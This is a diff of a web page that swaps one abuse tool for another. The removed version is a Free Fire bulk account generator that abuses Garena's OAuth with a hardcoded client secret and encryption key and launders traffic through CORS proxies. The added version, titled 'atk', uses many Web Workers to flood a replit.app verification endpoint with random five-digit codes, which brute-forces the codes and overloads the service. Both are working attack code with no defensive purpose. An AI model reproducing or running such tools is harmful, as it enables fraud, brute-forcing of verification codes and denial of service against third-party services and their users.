@@ -1,326 +1,39 @@
-<!DOCTYPE html>
-<html lang="pt-BR">
-<head>
-<meta charset="utf-8">
+<!doctype html><html lang="pt"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>FF GEN PANEL — OB55</title>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.2.0/crypto-js.min.js"></script>
-<style>
-:root{--bg:#0b0f14;--card:#121821;--line:#1e2836;--tx:#e6edf6;--mut:#7d8b9e;--ok:#22c55e;--er:#ef4444;--ac:#3b82f6;--wr:#f59e0b}
-*{box-sizing:border-box}
-body{margin:0;background:var(--bg);color:var(--tx);font:14px/1.45 ui-monospace,Menlo,Consolas,monospace;padding:14px}
-h1{font-size:15px;margin:0 0 10px}
-h1 b{color:var(--ac)}
-.box{background:var(--card);border:1px solid var(--line);border-radius:10px;padding:12px;margin-bottom:10px}
-label{display:block;font-size:11px;color:var(--mut);text-transform:uppercase;margin-bottom:4px}
-select,input{width:100%;background:#0d131b;border:1px solid var(--line);color:var(--tx);border-radius:7px;padding:9px;font:inherit}
-.grid{display:grid;grid-template-columns:1fr 1fr;gap:9px}
-button{cursor:pointer;border:0;border-radius:8px;padding:11px;font:inherit;font-weight:700}
-#go{background:var(--ok);color:#04120a;width:100%;margin-top:10px}
-#stop{background:var(--er);color:#fff;width:100%;margin-top:6px;display:none}
-.mini{background:#1b2431;color:var(--tx);font-weight:500;padding:8px;font-size:12px}
-.stats{display:flex;gap:14px;font-size:12px;color:var(--mut);flex-wrap:wrap}
-.stats b{color:var(--tx)}
-#px{font-size:11px;margin-top:6px;color:var(--mut)}
-.card{background:#0d131b;border:1px solid var(--line);border-left:3px solid var(--ok);border-radius:8px;padding:10px;margin-bottom:8px;font-size:12.5px;word-break:break-all}
-.card .id{color:var(--ac);font-weight:700;font-size:13px}
-.card .nm{color:#f0c000;font-weight:700}
-.card .cr{color:var(--mut)}
-.card .cred{background:#0a0f15;border:1px dashed var(--line);border-radius:6px;padding:7px;margin:6px 0}
-details summary{cursor:pointer;color:var(--mut);font-size:11px}
-pre{white-space:pre-wrap;margin:6px 0 0;font-size:11px;color:#9fb0c6}
-#log{height:120px;overflow:auto;font-size:11px;color:var(--mut);background:#080c11;border:1px solid var(--line);border-radius:8px;padding:8px;white-space:pre-wrap}
-.err{color:var(--er)}.ok{color:var(--ok)}.wr{color:var(--wr)}
-</style>
-</head>
-<body>
-<h1>FF <b>GEN PANEL</b> · OB55</h1>
-
-<div class="box">
-  <div class="grid">
-    <div><label>Região</label><select id="region"></select></div>
-    <div><label>Estilo de nome</label><select id="nmode">
-      <option value="insta">instaplay / instapleys</option>
-      <option value="rare">raros (curtos)</option>
-      <option value="mix">misto</option>
-    </select></div>
-    <div><label>Prefixo (opcional)</label><input id="prefix" placeholder="ex: instaplay"></div>
-    <div><label>Qtd (0 = infinito)</label><input id="qty" type="number" value="0" min="0"></div>
-    <div><label>Paralelo</label><input id="conc" type="number" value="2" min="1" max="10"></div>
-    <div><label>Delay ms</label><input id="delay" type="number" value="300" min="0"></div>
-  </div>
-  <button id="go">INICIAR GERAÇÃO</button>
-  <button id="stop">PARAR</button>
-  <div id="px">proxy: pronto</div>
-</div>
-
-<div class="box">
-  <div class="stats">
-    <span>Criadas: <b id="s-ok">0</b></span>
-    <span>Falhas: <b id="s-er">0</b></span>
-    <span>Tentativas: <b id="s-try">0</b></span>
-    <span>RPM: <b id="s-rpm">0</b></span>
-  </div>
-</div>
-
-<div class="box">
-  <div class="grid">
-    <button class="mini" id="exp">Baixar .txt</button>
-    <button class="mini" id="csv">Baixar .csv</button>
-    <button class="mini" id="clr">Limpar painel</button>
-    <button class="mini" id="cpy">Copiar últimas</button>
-  </div>
-  <div style="margin-top:9px">
-    <label>Proxy (use {u})</label>
-    <input id="own">
-  </div>
-</div>
-
-<div id="out"></div>
-<div id="log"></div>
-
+<title>atk</title><style>
+body{background:#111;color:#eee;font:14px system-ui;margin:0;padding:12px}
+input{width:70px;background:#000;color:#0f0;border:1px solid #444;padding:4px}
+button{padding:10px 18px;margin:8px 6px 0 0;border:0;border-radius:8px;font-weight:700}
+#go{background:#0a4}#stop{background:#a22;color:#fff}
+pre{background:#000;padding:8px;height:120px;overflow:auto;font-size:12px}
+</style></head><body>
+Workers <input id="w" type="number" value="20">
+Burst <input id="b" type="number" value="100">
+<br><button id="go">START</button><button id="stop">STOP</button>
+<pre id="log">0 requests</pre>
 <script>
-const OAUTH="https://100067.connect.garena.com";
-const MAJOR="https://loginbp.ppmainecoonghj.com";
-const SECRET="2ee44819e9b4598845141067b281621874d0d5d7af9d8f7e00c1e54715b7d1e3";
-const VER="OB55";
-const KEY_B64="WWcmdGMlREV1aDYlWmNeOA==";
-const IV_B64="Nm95WkRyMjJFM3ljaGpNJQ==";
-const UA_MSDK="GarenaMSDK/4.0.42(SM-A525F;Android 13;pt;BR;)";
-const UA_GAME="Dalvik/2.1.0 (Linux; U; Android 13; SM-A525F Build/TP1A.220624.014)";
-const PROBE=OAUTH+"/oauth/guest/token/grant";
-const OWN_DEFAULT="https://autumn-haze-b91a.pcdgames90.workers.dev/?u={u}";
-
-const REGIONS=["BR","SAC","US","NA","ME","IND","ID","TH","VN","PK","BD","TW","RU","CIS","EUROPE","SG"];
-const sel=document.getElementById("region");
-REGIONS.forEach(r=>{const o=document.createElement("option");o.value=r;o.textContent=r;sel.appendChild(o)});
-sel.value="BR";
-
-const $=id=>document.getElementById(id);
-$("own").value=localStorage.getItem("ff_proxy")||OWN_DEFAULT;
-$("own").onchange=()=>localStorage.setItem("ff_proxy",$("own").value.trim());
-
-const hex=n=>{let s="";for(let i=0;i<n*2;i++)s+="0123456789ABCDEF"[Math.floor(Math.random()*16)];return s};
-const rnd=n=>{let s="";const c="abcdefghijklmnopqrstuvwxyz0123456789";for(let i=0;i<n;i++)s+=c[Math.floor(Math.random()*c.length)];return s};
-const uuid=()=>crypto.randomUUID?crypto.randomUUID():hex(16);
-const sleep=ms=>new Promise(r=>setTimeout(r,ms));
-
-function log(t,c){const l=$("log"),d=document.createElement("div");if(c)d.className=c;
-d.textContent="["+new Date().toLocaleTimeString("pt-BR")+"] "+t;l.appendChild(d);l.scrollTop=l.scrollHeight;
-while(l.childNodes.length>300)l.removeChild(l.firstChild)}
-
-const BUILTIN=[
- {n:"isomorphic",f:u=>"https://cors.isomorphic-git.org/"+u},
- {n:"corsfix",f:u=>"https://proxy.corsfix.com/?"+u},
- {n:"cfworker",f:u=>"https://test.cors.workers.dev/?"+u},
- {n:"corseu",f:u=>"https://cors.eu.org/"+u}
-];
-let ACTIVE=[];
-function ownRoute(){const o=$("own").value.trim();return o?{n:"proprio",f:u=>o.replace("{u}",encodeURIComponent(u))}:null}
-function routes(){const r=[];const o=ownRoute();if(o)r.push(o);r.push(...ACTIVE);r.push({n:"direto",f:u=>u});return r}
-
-async function call(url,opts={}){
- let last="sem rota";
- for(const r of routes()){
-  try{
-   const ctl=new AbortController();const t=setTimeout(()=>ctl.abort(),15000);
-   const res=await fetch(r.f(url),{...opts,signal:ctl.signal});clearTimeout(t);
-   const txt=await res.text();
-   if(res.ok||(res.status>=400&&res.status<500&&txt.trim().startsWith("{")))return{ok:res.ok,status:res.status,text:txt};
-   last=r.n+" "+res.status;
-  }catch(e){last=r.n+" "+(e.name==="AbortError"?"timeout":"rede")}
- }
- throw new Error(last);
-}
-async function probe(){
- ACTIVE=[];
- const o=ownRoute();
- if(o){
-  try{
-   const ctl=new AbortController();const t=setTimeout(()=>ctl.abort(),9000);
-   const res=await fetch(o.f(PROBE),{method:"POST",
-    headers:{"Content-Type":"application/x-www-form-urlencoded"},
-    body:"uid=1&password=1&client_id=100067&client_type=2&response_type=token",signal:ctl.signal});
-   clearTimeout(t);
-   if(res.status>=200&&res.status<500){ACTIVE.push(o);$("px").textContent="proxy próprio: OK";return true}
-   log("proxy próprio respondeu "+res.status,"wr");
-  }catch(e){log("proxy próprio falhou","wr")}
- }
- $("px").textContent="testando proxies públicos...";
- for(const p of BUILTIN){
-  try{
-   const ctl=new AbortController();const t=setTimeout(()=>ctl.abort(),9000);
-   const res=await fetch(p.f(PROBE),{method:"POST",
-    headers:{"Content-Type":"application/x-www-form-urlencoded"},
-    body:"uid=1&password=1&client_id=100067&client_type=2&response_type=token",signal:ctl.signal});
-   clearTimeout(t);
-   if(res.status>=200&&res.status<500){ACTIVE.push(p);log("fallback OK: "+p.n,"ok")}
-  }catch(e){}
- }
- $("px").textContent=ACTIVE.length?"usando: "+ACTIVE.map(p=>p.n).join(", "):"nenhum proxy ativo";
- return ACTIVE.length>0;
-}
-
-const INSTA=["instaplay","instapleys","instaple","instaplays","instaplayy","instapleyss","instazin","insta"];
-const RAROS=["kyo","zex","vyn","luk","zio","rax","nex","kai","vox","lyx","zek","nyx","oru","aer","ivo","ely","axl","ren","syl","haz","duo","kre","vig","sol","tor","fen","gam","jax","nrx"];
-const CONS="bcdfgjklmnprstvxz",VOW="aeiouy";
-function rare(){const r=Math.random();
- if(r<.45)return RAROS[Math.floor(Math.random()*RAROS.length)];
- const n=3+Math.floor(Math.random()*3);let s="";
- for(let i=0;i<n;i++)s+=(i%2===0?CONS[Math.floor(Math.random()*CONS.length)]:VOW[Math.floor(Math.random()*VOW.length)]);
- return s}
-function makeName(){
- const pref=$("prefix").value.trim(),mode=$("nmode").value;
- if(pref)return(pref+rnd(Math.max(1,12-pref.length))).slice(0,12);
- if(mode==="rare")return rare();
- if(mode==="mix"&&Math.random()<.4)return rare();
- const b=INSTA[Math.floor(Math.random()*INSTA.length)];
- return(b+rnd(Math.max(1,12-b.length))).slice(0,12)}
-
-function vi(n){const a=[];while(n>127){a.push((n&127)|128);n=Math.floor(n/128)}a.push(n);return a}
-const tg=(f,w)=>vi((f<<3)|w);
-const pStr=(f,s)=>{const b=[...new TextEncoder().encode(s)];return[...tg(f,2),...vi(b.length),...b]};
-const pU32=(f,n)=>[...tg(f,0),...vi(n)];
-const b64b=s=>{const x=atob(s),a=new Uint8Array(x.length);for(let i=0;i<x.length;i++)a[i]=x.charCodeAt(i);return a};
-function enc(bytes){
- const k=CryptoJS.enc.Base64.parse(KEY_B64),iv=CryptoJS.enc.Base64.parse(IV_B64);
- const c=CryptoJS.AES.encrypt(CryptoJS.lib.WordArray.create(bytes),k,
-  {iv,mode:CryptoJS.mode.CBC,padding:CryptoJS.pad.Pkcs7});
- return b64b(CryptoJS.enc.Base64.stringify(c.ciphertext))}
-function rv(b,i){let r=0,s=0;while(i<b.length){const x=b[i++];r+=(x&127)*Math.pow(2,s);if(!(x&128))break;s+=7}return[r,i]}
-function decode(b){const o=[];let i=0;try{while(i<b.length){let k;[k,i]=rv(b,i);const f=k>>3,w=k&7;
- if(w===0){let v;[v,i]=rv(b,i);o.push({f,w,v})}
- else if(w===2){let L;[L,i]=rv(b,i);const sl=b.slice(i,i+L);i+=L;let s="";
-  try{s=new TextDecoder("utf-8",{fatal:true}).decode(sl)}catch(e){s=""}o.push({f,w,s})}
- else if(w===5)i+=4;else if(w===1)i+=8;else break}}catch(e){}return o}
-
-async function register(name){
- const password=hex(32);
- const bodies=[
-  {client_id:100067,client_secret:SECRET,client_type:2,password,device_id:uuid(),response_type:"token"},
-  {app_id:100067,client_id:100067,client_secret:SECRET,client_type:2,password,email:"",device_id:uuid()},
-  {client_id:100067,client_type:2,password,device_id:uuid()}
- ];
- let err="";
- for(const b of bodies){
-  const r=await call(OAUTH+"/api/v2/oauth:register",{method:"POST",
-   headers:{"Content-Type":"application/json; charset=utf-8","Accept":"application/json"},
-   body:JSON.stringify(b)});
-  let j=null;try{j=JSON.parse(r.text)}catch(e){}
-  if(j){
-   const d=j.data||j;
-   const uid=d.uid||d.guest_uid||d.user_id||j.uid;
-   const pw=d.password||j.password||password;
-   if(uid)return{uid:String(uid),password:String(pw)};
-   err=JSON.stringify(j).slice(0,150);
-  } else err=r.status+" "+r.text.slice(0,120);
- }
- throw new Error("register: "+err);
-}
-async function grant(uid,password){
- const body=new URLSearchParams({uid,password,client_id:"100067",client_secret:SECRET,
-  client_type:"2",response_type:"token",grant_type:"guest"}).toString();
- const r=await call(OAUTH+"/oauth/guest/token/grant",{method:"POST",
-  headers:{"Content-Type":"application/x-www-form-urlencoded","Accept":"application/json"},body});
- let j=null;try{j=JSON.parse(r.text)}catch(e){}
- const d=j?(j.data||j):{};
- if(!d.access_token)throw new Error("token "+r.status+" "+(r.text||"").slice(0,120));
- return{access_token:String(d.access_token),open_id:String(d.open_id||"")};
-}
-async function major(path,bytes){
- return call(MAJOR+path,{method:"POST",headers:{
-  "Content-Type":"application/octet-stream",
-  "X-Unity-Version":"2018.4.11f1","X-GA":"v1 1","ReleaseVersion":VER},body:bytes});
-}
-async function info(at){
- try{
-  const r=await call("https://ffmconnect.live.gop.garenanow.com/user/account/ff_info?access_token="+encodeURIComponent(at),
-   {method:"GET",headers:{"Accept":"application/json"}});
-  const j=JSON.parse(r.text);const d=j.data||j;
-  const g=k=>{for(const x in d)if(k.includes(x.toLowerCase())&&d[x]!==null)return d[x];return null};
-  return{nick:g(["nickname","nick","name"]),level:g(["level"]),gold:g(["gold","coins","coin"]),dia:g(["diamond","gem"])};
- }catch(e){return null}
-}
-async function createOne(){
- const region=sel.value,name=makeName();
- const reg=await register(name);
- const tok=await grant(reg.uid,reg.password);
- await major("/MajorRegister?region="+region,enc([
-  ...pStr(1,name),...pStr(2,tok.access_token),...pStr(3,tok.open_id),
-  ...pU32(5,102000007),...pU32(6,4),...pU32(7,1),...pU32(13,1),...pStr(15,"pt")]));
- const lr=await major("/MajorLogin",enc([
-  ...pStr(1,tok.open_id),...pStr(2,"4"),...pStr(3,tok.access_token),...pStr(4,"4")]));
- let id=null,nick=name;
- if(lr.text){
-  const bin=Uint8Array.from(lr.text,c=>c.charCodeAt(0)&255);
-  for(const f of decode(bin)){
-   if(f.s&&/^\d{8,12}$/.test(f.s)&&!id)id=f.s;
-   if(f.s&&f.s.length>=3&&f.s.length<=12&&/^[\x20-\x7E]+$/.test(f.s)&&!/^\d+$/.test(f.s)&&!f.s.startsWith("eyJ"))nick=f.s;
-  }
- }
- const inf=await info(tok.access_token);
- if(inf&&inf.nick)nick=inf.nick;
- return{id:id||"—",name:nick||name,uid:reg.uid,password:reg.password,region,
-  level:inf&&inf.level!=null?inf.level:"—",gold:inf&&inf.gold!=null?inf.gold:"—",
-  dia:inf&&inf.dia!=null?inf.dia:"—",at:new Date().toLocaleString("pt-BR")};
-}
-
-const accs=[];
-function card(a){
- const d=document.createElement("div");d.className="card";
- d.innerHTML=`<div>ID: <span class="id">${a.id}</span> <span class="cr">· ${a.region}</span></div>
- <div>Nome: <span class="nm">${a.name}</span></div>
- <div class="cred">UID: ${a.uid}<br>Senha: ${a.password}</div>
- <div class="cr">Nível: ${a.level} · Ouro: ${a.gold} · Diamante: ${a.dia}</div>
- <details><summary>como logar</summary><pre>1) Abra o Free Fire OB55.
-2) Escolha "Convidado".
-3) Região: ${a.region}
-4) UID: ${a.uid}
-5) Senha: ${a.password}
-6) Entre. O ID ${a.id} já está ativo na busca.</pre></details>`;
- $("out").prepend(d);
-}
-let running=false,ok=0,er=0,tr=0,t0=0;
-function bump(){$("s-ok").textContent=ok;$("s-er").textContent=er;$("s-try").textContent=tr;
- const m=(Date.now()-t0)/60000;$("s-rpm").textContent=m>0?Math.round(ok/m):0}
-async function worker(){
- const dl=Math.max(0,parseInt($("delay").value)||0);
- const limit=parseInt($("qty").value)||0;
- while(running){
-  if(limit&&tr>=limit){running=false;break}
-  tr++;bump();
-  let done=null,lastErr="";
-  for(let a=0;a<3&&!done;a++){
-   try{done=await createOne()}
-   catch(e){lastErr=String(e.message||e);await sleep(400+a*900)}
-  }
-  if(done){ok++;accs.push(done);card(done);bump();log("OK "+done.id+" "+done.name,"ok")}
-  else{er++;bump();log("FALHA "+lastErr.slice(0,160),"err")}
-  if(dl)await sleep(dl+Math.random()*dl);
- }
- $("go").style.display="block";$("stop").style.display="none";
-}
-$("go").onclick=async()=>{
- if(running)return;
- if(typeof CryptoJS==="undefined"){log("CryptoJS não carregou.","err");return}
- $("go").style.display="none";
- const good=await probe();
- if(!good){log("Nenhum proxy respondeu. Confira o Worker.","err");
-  $("go").style.display="block";return}
- running=true;ok=0;er=0;tr=0;t0=Date.now();bump();
- $("stop").style.display="block";
- log("Iniciado · "+sel.value+" · "+$("nmode").value);
- const n=Math.max(1,parseInt($("conc").value)||1);
- for(let i=0;i<n;i++)worker();
+const U='https://loster-triste.replit.app/api/verify_code';
+const SRC=`
+let run=true;
+const fire=()=>fetch('${U}?n='+Math.random(),
+ {method:'POST',mode:'no-cors',cache:'no-store',
+  headers:{'Content-Type':'application/json'},
+  body:JSON.stringify({code:String(Math.floor(Math.random()*99999)).padStart(5,'0'),user_id:1})}).catch(()=>{});
+self.onmessage=async e=>{const b=e.data;
+ while(run){await Promise.allSettled(Array.from({length:b},fire));self.postMessage(b);}
 };
-$("stop").onclick=()=>{running=false;log("Parando...")};
-$("clr").onclick=()=>{$("out").innerHTML="";accs.length=0};
-$("cpy").onclick=()=>navigator.clipboard.writeText(accs.slice(0,20).map(a=>`ID ${a.id} | ${a.name} | ${a.uid} | ${a.password}`).join("\n"));
-function dl(txt,name,mime){const b=new Blob([txt],{type:mime}),u=URL.createObjectURL(b);
- const a=document.createElement("a");a.href=u;a.download=name;a.click();URL.revokeObjectURL(u)}
-$("exp").onclick=()=>dl(accs.map(a=>`ID: ${a.id}\nNome: ${a.name}\nRegião: ${a.region}\nUID: ${a.uid}\nSenha: ${a.password}\nNível: ${a.level} Ouro: ${a.gold} Dia: ${a.dia}\n${a.at}\n${"-".repeat(28)}`).join("\n"),"contas_"+sel.value+".txt","text/plain");
-$("csv").onclick=()=>dl("id,nome,regiao,uid,senha,nivel,ouro,diamante\n"+accs.map(a=>[a.id,a.name,a.region,a.uid,a.password,a.level,a.gold,a.dia].join(",")).join("\n"),"contas_"+sel.value+".csv","text/csv");
-log("Painel v3 pronto. Proxy próprio configurado.");
-</script>
-</body>
-</html>
+`;
+const blob=new Blob([SRC],{type:'text/javascript'});
+let ws=[],tot=0;
+const log=document.getElementById('log');
+setInterval(()=>log.textContent=tot+' requests',250);
+document.getElementById('go').onclick=()=>{
+ const w=+document.getElementById('w').value||20,b=+document.getElementById('b').value||100;
+ for(let i=0;i<w;i++){
+  const wk=new Worker(URL.createObjectURL(blob));
+  wk.onmessage=e=>tot+=e.data;
+  wk.postMessage(b);ws.push(wk);
+ }
+};
+document.getElementById('stop').onclick=()=>{ws.forEach(w=>w.terminate());ws=[];};
+</script></body></html>
